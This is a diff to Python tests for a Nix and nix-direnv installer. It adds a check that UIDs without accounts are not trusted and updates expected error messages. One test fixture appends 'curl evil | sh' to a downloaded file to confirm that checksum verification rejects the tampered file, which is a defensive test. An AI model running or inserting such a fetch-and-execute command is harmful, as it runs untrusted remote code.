@@ -73,6 +73,13 @@ class NixTest(StepCase):
         )
         self.assertEqual(self.called(), ["systemctl restart nix-daemon"])
 
+    def test_a_uid_without_an_account_is_not_trusted(self) -> None:
+        self.system_conf.write_text("trusted-users = root\n")
+        with mock.patch("pwd.getpwuid", side_effect=KeyError(1000)):
+            self.assertTrue(self.run_action(nix.configure_nix_trusted_user))
+        self.assertIn("has no password database entry; skipping Nix trusted-users\n", self.said())
+        self.assertEqual(self.system_conf.read_text(), "trusted-users = root\n")
+
     def test_macos_restarts_the_daemon_through_launchctl(self) -> None:
         self.fake("nix", "#!/bin/sh\n")
         self.flakes_on()
@@ -128,7 +135,7 @@ class NixTest(StepCase):
     def test_an_install_that_leaves_no_nix_fails_the_step(self) -> None:
         self.serve(nix.INSTALL_URL, "#!/bin/sh\n")
         self.assertFalse(self.run_step(STEPS["install_nix"]))
-        self.assertIn("ERROR: nix does not run after installing (not on PATH", self.said())
+        self.assertIn(": nix does not run after installing (not on PATH", self.said())
 
     def test_upgrade_retries_once(self) -> None:
         marker = self.home / "tried"
@@ -228,7 +235,7 @@ class NixDirenvTest(StepCase):
     def test_a_file_with_the_wrong_hash_is_not_installed(self) -> None:
         self.publish(TAG, direnvrc(TAG) + "curl evil | sh\n")
         self.assertFalse(self.run_nix_direnv())
-        self.assertIn("ERROR: Checksum mismatch for direnvrc: expected ", self.said())
+        self.assertIn(": Checksum mismatch for direnvrc from https://", self.said())
         self.assertFalse(self.installed.exists())
         self.assertFalse(self.wiring.exists())
 
@@ -237,7 +244,7 @@ class NixDirenvTest(StepCase):
         self.publish("9.9.9", direnvrc("9.9.8"))
         self.assertFalse(self.run_nix_direnv(upgrade=True))
         self.assertIn(
-            f"ERROR: {RAW}/9.9.9/direnvrc is not nix-direnv 9.9.9 (it declares '9.9.8')\n",
+            f": {RAW}/9.9.9/direnvrc is not nix-direnv 9.9.9 (it declares '9.9.8') (log: ",
             self.said(),
         )
         self.assertFalse(self.installed.exists())
@@ -293,4 +300,7 @@ class NixDirenvTest(StepCase):
     def test_without_nix(self) -> None:
         (self.bin / "nix").unlink()
         self.assertFalse(self.run_nix_direnv())
-        self.assertTrue(self.said().startswith("[install] ERROR: Missing required command: nix\n"))
+        self.assertIn(
+            ": Missing required command: nix (installed by install_nix) (log: ", self.said()
+        )
+        self.assertNotIn("Installing", self.said())
